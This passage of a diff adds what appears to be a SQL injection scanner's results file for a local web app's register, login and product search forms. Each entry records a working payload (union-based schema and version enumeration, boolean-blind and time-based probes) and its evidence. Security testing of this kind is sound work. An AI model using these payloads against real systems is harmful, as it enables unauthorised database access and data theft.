+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/register",
+            "parameter": "phone_number",
+            "payload": "\" AND 1=LIKE('ABC',UPPER('abc'))--",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/register",
+            "parameter": "phone_number",
+            "payload": "1' AND 1=1--",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/register",
+            "parameter": "phone_number",
+            "payload": "1' AND 1=2--",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/register",
+            "parameter": "phone_number",
+            "payload": "1 AND 1=LIKE('ABC',UPPER('abc'))",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/register",
+            "parameter": "phone_number",
+            "payload": "AND 1=1",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/register",
+            "parameter": "phone_number",
+            "payload": "AND 1=2",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/register",
+            "parameter": "phone_number",
+            "payload": "AND 'a'='a'",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/register",
+            "parameter": "phone_number",
+            "payload": "AND 'a'='b'",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/register",
+            "parameter": "username",
+            "payload": "' UNION SELECT 1,2,3--",
+            "type": "union_based",
+            "original_value": "",
+            "evidence": "Union-based: user found in response",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/register",
+            "parameter": "username",
+            "payload": "' UNION SELECT 1,2,sqlite_version()--",
+            "type": "union_based",
+            "original_value": "",
+            "evidence": "Union-based: user found in response",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/register",
+            "parameter": "username",
+            "payload": "' UNION SELECT NULL, @@version, NULL--",
+            "type": "union_based",
+            "original_value": "",
+            "evidence": "Union-based: user found in response",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/register",
+            "parameter": "username",
+            "payload": "' UNION SELECT NULL, banner, NULL FROM v$version WHERE ROWNUM=1--",
+            "type": "union_based",
+            "original_value": "",
+            "evidence": "Union-based: user found in response",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/register",
+            "parameter": "username",
+            "payload": "' UNION SELECT NULL, version(), NULL--",
+            "type": "union_based",
+            "original_value": "",
+            "evidence": "Union-based: user found in response",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/register",
+            "parameter": "username",
+            "payload": "' UNION SELECT name, NULL, NULL FROM sysobjects WHERE xtype = 'U'--",
+            "type": "union_based",
+            "original_value": "",
+            "evidence": "Union-based: user found in response",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/register",
+            "parameter": "username",
+            "payload": "' UNION SELECT name, sql, NULL FROM sqlite_master WHERE type='table'--",
+            "type": "union_based",
+            "original_value": "",
+            "evidence": "Union-based: user found in response",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/register",
+            "parameter": "username",
+            "payload": "' UNION SELECT table_name, NULL, NULL FROM all_tables--",
+            "type": "union_based",
+            "original_value": "",
+            "evidence": "Union-based: user found in response",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/register",
+            "parameter": "username",
+            "payload": "' UNION SELECT table_name, table_schema, NULL FROM information_schema.tables--",
+            "type": "union_based",
+            "original_value": "",
+            "evidence": "Union-based: user found in response",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/register",
+            "parameter": "username",
+            "payload": "' AND 1=1",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/register",
+            "parameter": "username",
+            "payload": "' AND 1=2",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/register",
+            "parameter": "username",
+            "payload": "' AND 'a'='a'",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/register",
+            "parameter": "username",
+            "payload": "' AND 'a'='b'",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/register",
+            "parameter": "username",
+            "payload": "' AND 1=LIKE('ABC',UPPER('abc'))--",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/register",
+            "parameter": "username",
+            "payload": "\" AND 1=1",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/register",
+            "parameter": "username",
+            "payload": "\" AND 1=2",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/register",
+            "parameter": "username",
+            "payload": "\" AND 'a'='a'",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/register",
+            "parameter": "username",
+            "payload": "\" AND 'a'='b'",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/register",
+            "parameter": "username",
+            "payload": "\" AND 1=LIKE('ABC',UPPER('abc'))--",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/register",
+            "parameter": "username",
+            "payload": "1' AND 1=1--",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/register",
+            "parameter": "username",
+            "payload": "1' AND 1=2--",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/register",
+            "parameter": "username",
+            "payload": "1 AND 1=LIKE('ABC',UPPER('abc'))",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/register",
+            "parameter": "username",
+            "payload": "AND 1=1",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/register",
+            "parameter": "username",
+            "payload": "AND 1=2",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/register",
+            "parameter": "username",
+            "payload": "AND 'a'='a'",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/register",
+            "parameter": "username",
+            "payload": "AND 'a'='b'",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/register",
+            "parameter": "password",
+            "payload": "' UNION SELECT 1,2,3--",
+            "type": "union_based",
+            "original_value": "",
+            "evidence": "Union-based: user found in response",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/register",
+            "parameter": "password",
+            "payload": "' UNION SELECT 1,2,sqlite_version()--",
+            "type": "union_based",
+            "original_value": "",
+            "evidence": "Union-based: user found in response",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/register",
+            "parameter": "password",
+            "payload": "' UNION SELECT NULL, @@version, NULL--",
+            "type": "union_based",
+            "original_value": "",
+            "evidence": "Union-based: user found in response",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/register",
+            "parameter": "password",
+            "payload": "' UNION SELECT NULL, banner, NULL FROM v$version WHERE ROWNUM=1--",
+            "type": "union_based",
+            "original_value": "",
+            "evidence": "Union-based: user found in response",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/register",
+            "parameter": "password",
+            "payload": "' UNION SELECT NULL, version(), NULL--",
+            "type": "union_based",
+            "original_value": "",
+            "evidence": "Union-based: user found in response",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/register",
+            "parameter": "password",
+            "payload": "' UNION SELECT name, NULL, NULL FROM sysobjects WHERE xtype = 'U'--",
+            "type": "union_based",
+            "original_value": "",
+            "evidence": "Union-based: user found in response",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/register",
+            "parameter": "password",
+            "payload": "' UNION SELECT name, sql, NULL FROM sqlite_master WHERE type='table'--",
+            "type": "union_based",
+            "original_value": "",
+            "evidence": "Union-based: user found in response",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/register",
+            "parameter": "password",
+            "payload": "' UNION SELECT table_name, NULL, NULL FROM all_tables--",
+            "type": "union_based",
+            "original_value": "",
+            "evidence": "Union-based: user found in response",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/register",
+            "parameter": "password",
+            "payload": "' UNION SELECT table_name, table_schema, NULL FROM information_schema.tables--",
+            "type": "union_based",
+            "original_value": "",
+            "evidence": "Union-based: user found in response",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/register",
+            "parameter": "password",
+            "payload": "' AND 1=1",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/register",
+            "parameter": "password",
+            "payload": "' AND 1=2",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/register",
+            "parameter": "password",
+            "payload": "' AND 'a'='a'",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/register",
+            "parameter": "password",
+            "payload": "' AND 'a'='b'",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/register",
+            "parameter": "password",
+            "payload": "' AND 1=LIKE('ABC',UPPER('abc'))--",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/register",
+            "parameter": "password",
+            "payload": "\" AND 1=1",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/register",
+            "parameter": "password",
+            "payload": "\" AND 1=2",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/register",
+            "parameter": "password",
+            "payload": "\" AND 'a'='a'",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/register",
+            "parameter": "password",
+            "payload": "\" AND 'a'='b'",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/register",
+            "parameter": "password",
+            "payload": "\" AND 1=LIKE('ABC',UPPER('abc'))--",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/register",
+            "parameter": "password",
+            "payload": "1' AND 1=1--",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/register",
+            "parameter": "password",
+            "payload": "1' AND 1=2--",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/register",
+            "parameter": "password",
+            "payload": "1 AND 1=LIKE('ABC',UPPER('abc'))",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/register",
+            "parameter": "password",
+            "payload": "AND 1=1",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/register",
+            "parameter": "password",
+            "payload": "AND 1=2",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/register",
+            "parameter": "password",
+            "payload": "AND 'a'='a'",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/register",
+            "parameter": "password",
+            "payload": "AND 'a'='b'",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/login",
+            "parameter": "username",
+            "payload": "'; SELECT pg_sleep(5)--",
+            "type": "time_based",
+            "original_value": "",
+            "evidence": "Time-based: response time exceeded",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/login",
+            "parameter": "username",
+            "payload": "' AND 1=1",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/login",
+            "parameter": "username",
+            "payload": "' AND 1=2",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/login",
+            "parameter": "username",
+            "payload": "' AND 'a'='a'",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/login",
+            "parameter": "username",
+            "payload": "' AND 'a'='b'",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/login",
+            "parameter": "username",
+            "payload": "' AND 1=LIKE('ABC',UPPER('abc'))--",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/login",
+            "parameter": "username",
+            "payload": "\" AND 'a'='a'",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/login",
+            "parameter": "username",
+            "payload": "\" AND 'a'='b'",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/login",
+            "parameter": "username",
+            "payload": "\" AND 1=LIKE('ABC',UPPER('abc'))--",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/login",
+            "parameter": "username",
+            "payload": "1 AND 1=LIKE('ABC',UPPER('abc'))",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/login",
+            "parameter": "username",
+            "payload": "AND 'a'='a'",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/login",
+            "parameter": "username",
+            "payload": "AND 'a'='b'",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/login",
+            "parameter": "password",
+            "payload": "' AND 1=1",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/login",
+            "parameter": "password",
+            "payload": "' AND 1=2",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/login",
+            "parameter": "password",
+            "payload": "' AND 'a'='a'",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/login",
+            "parameter": "password",
+            "payload": "' AND 'a'='b'",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/login",
+            "parameter": "password",
+            "payload": "' AND 1=LIKE('ABC',UPPER('abc'))--",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/login",
+            "parameter": "password",
+            "payload": "\" AND 1=1",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/login",
+            "parameter": "password",
+            "payload": "\" AND 1=2",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/login",
+            "parameter": "password",
+            "payload": "\" AND 'a'='a'",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/login",
+            "parameter": "password",
+            "payload": "\" AND 'a'='b'",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/login",
+            "parameter": "password",
+            "payload": "\" AND 1=LIKE('ABC',UPPER('abc'))--",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/login",
+            "parameter": "password",
+            "payload": "1' AND 1=1--",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/login",
+            "parameter": "password",
+            "payload": "1' AND 1=2--",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/login",
+            "parameter": "password",
+            "payload": "1 AND 1=LIKE('ABC',UPPER('abc'))",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/login",
+            "parameter": "password",
+            "payload": "AND 1=1",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/login",
+            "parameter": "password",
+            "payload": "AND 1=2",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/login",
+            "parameter": "password",
+            "payload": "AND 'a'='a'",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/login",
+            "parameter": "password",
+            "payload": "AND 'a'='b'",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/products/search",
+            "parameter": "query",
+            "payload": "' AND 1=1",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/products/search",
+            "parameter": "query",
+            "payload": "' AND 1=2",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/products/search",
+            "parameter": "query",
+            "payload": "' AND 'a'='a'",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/products/search",
+            "parameter": "query",
+            "payload": "' AND 'a'='b'",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/products/search",
+            "parameter": "query",
+            "payload": "' AND 1=LIKE('ABC',UPPER('abc'))--",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/products/search",
+            "parameter": "query",
+            "payload": "\" AND 1=1",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/products/search",
+            "parameter": "query",
+            "payload": "\" AND 1=2",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/products/search",
+            "parameter": "query",
+            "payload": "\" AND 'a'='a'",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/products/search",
+            "parameter": "query",
+            "payload": "\" AND 'a'='b'",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/products/search",
+            "parameter": "query",
+            "payload": "\" AND 1=LIKE('ABC',UPPER('abc'))--",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/products/search",
+            "parameter": "query",
+            "payload": "1' AND 1=1--",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/products/search",
+            "parameter": "query",
+            "payload": "1' AND 1=2--",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/products/search",
+            "parameter": "query",
+            "payload": "1 AND 1=LIKE('ABC',UPPER('abc'))",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/products/search",
+            "parameter": "query",
+            "payload": "AND 1=1",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/products/search",
+            "parameter": "query",
+            "payload": "AND 1=2",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/products/search",
+            "parameter": "query",
+            "payload": "AND 'a'='a'",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/products/search",
+            "parameter": "query",
+            "payload": "AND 'a'='b'",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/products/search",
+            "parameter": "query",
+            "payload": "' AND 1=1",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/products/search",
+            "parameter": "query",
+            "payload": "' AND 1=2",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/products/search",
+            "parameter": "query",
+            "payload": "' AND 'a'='a'",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/products/search",
+            "parameter": "query",
+            "payload": "' AND 'a'='b'",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/products/search",
+            "parameter": "query",
+            "payload": "' AND 1=LIKE('ABC',UPPER('abc'))--",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/products/search",
+            "parameter": "query",
+            "payload": "\" AND 1=1",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/products/search",
+            "parameter": "query",
+            "payload": "\" AND 1=2",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/products/search",
+            "parameter": "query",
+            "payload": "\" AND 'a'='a'",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/products/search",
+            "parameter": "query",
+            "payload": "\" AND 'a'='b'",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/products/search",
+            "parameter": "query",
+            "payload": "\" AND 1=LIKE('ABC',UPPER('abc'))--",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/products/search",
+            "parameter": "query",
+            "payload": "1' AND 1=1--",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/products/search",
+            "parameter": "query",
+            "payload": "1' AND 1=2--",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/products/search",
+            "parameter": "query",
+            "payload": "1 AND 1=LIKE('ABC',UPPER('abc'))",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/products/search",
+            "parameter": "query",
+            "payload": "AND 1=1",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/products/search",
+            "parameter": "query",
+            "payload": "AND 1=2",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/products/search",
+            "parameter": "query",
+            "payload": "AND 'a'='a'",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/products/search",
+            "parameter": "query",
+            "payload": "AND 'a'='b'",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/products/search",
+            "parameter": "query",
+            "payload": "' AND 1=1",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/products/search",
+            "parameter": "query",
+            "payload": "' AND 1=2",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/products/search",
+            "parameter": "query",
+            "payload": "' AND 'a'='a'",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/products/search",
+            "parameter": "query",
+            "payload": "' AND 'a'='b'",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/products/search",
+            "parameter": "query",
+            "payload": "' AND 1=LIKE('ABC',UPPER('abc'))--",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/products/search",
+            "parameter": "query",
+            "payload": "\" AND 1=1",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/products/search",
+            "parameter": "query",
+            "payload": "\" AND 1=2",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/products/search",
+            "parameter": "query",
+            "payload": "\" AND 'a'='a'",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/products/search",
+            "parameter": "query",
+            "payload": "\" AND 'a'='b'",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/products/search",
+            "parameter": "query",
+            "payload": "\" AND 1=LIKE('ABC',UPPER('abc'))--",
+            "type": "blind_based",
+            "original_value": "",
+            "evidence": "Boolean-based: content changed",
+            "source": "URL"
+        },
+        {
+            "url": "http://localhost:3000/products/search",
